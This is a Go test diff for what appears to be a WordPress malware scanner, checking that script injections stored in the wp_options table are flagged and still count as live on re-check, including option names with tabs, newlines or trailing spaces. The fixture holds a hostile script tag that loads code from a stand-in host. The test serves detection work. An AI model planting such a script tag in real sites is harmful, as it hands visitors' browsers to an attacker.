@@ -471,3 +471,36 @@ func TestVerifyDBSpamInjection(t *testing.T) {
 		}
 	})
 }
+
+func TestVerifyDBOptionsInjectionUnescapesName(t *testing.T) {
+	for _, stored := range []string{`Vendor\Plugin\Settings`, "tab\tname", "line\nname", " lead", "trail\u00a0"} {
+		t.Run(fmt.Sprintf("%q", stored), func(t *testing.T) {
+			withMockOS(t, &wpVerifyOS{t: t, account: "alice", dbName: "alice_wp"})
+			payload := `<script src="https://loader.example.tk/a.js"></script>`
+			esc := strings.NewReplacer(`\`, `\\`, "\n", `\n`, "\t", `\t`)
+			mysqlclient.SetPerAccountQueryForTest(func(_ context.Context, _ mysqlclient.Creds, q string, args ...any) ([]string, error) {
+				if len(args) == 0 && strings.Contains(q, "option_id LIMIT") && !strings.Contains(q, "<svg") {
+					return []string{esc.Replace(stored) + "\t" + payload + "\t9"}, nil
+				}
+				if len(args) > 0 && args[0] == strings.Trim(stored, " \u00a0") {
+					// Outer spaces are gone from the finding. A clean row of
+					// the plain name must not answer for the flagged one.
+					rows := []string{"a clean row"}
+					if args[0] == stored || strings.Contains(q, "option_name LIKE ?") {
+						rows = append(rows, payload)
+					}
+					return rows, nil
+				}
+				return nil, nil
+			})
+			t.Cleanup(func() { mysqlclient.SetPerAccountQueryForTest(nil) })
+			fs := checkWPOptions("alice", wpDBCreds{dbName: "alice_wp", dbHost: "localhost", dbUser: "u"}, "wp_")
+			if len(fs) != 1 || fs[0].Check != "db_options_injection" {
+				t.Fatalf("scan: %+v", fs)
+			}
+			if res := verifyDBOptionsInjection(fs[0].Message, fs[0].Details); !res.Checked || res.Resolved {
+				t.Fatalf("live injection re-check: %+v", res)
+			}
+		})
+	}
+}
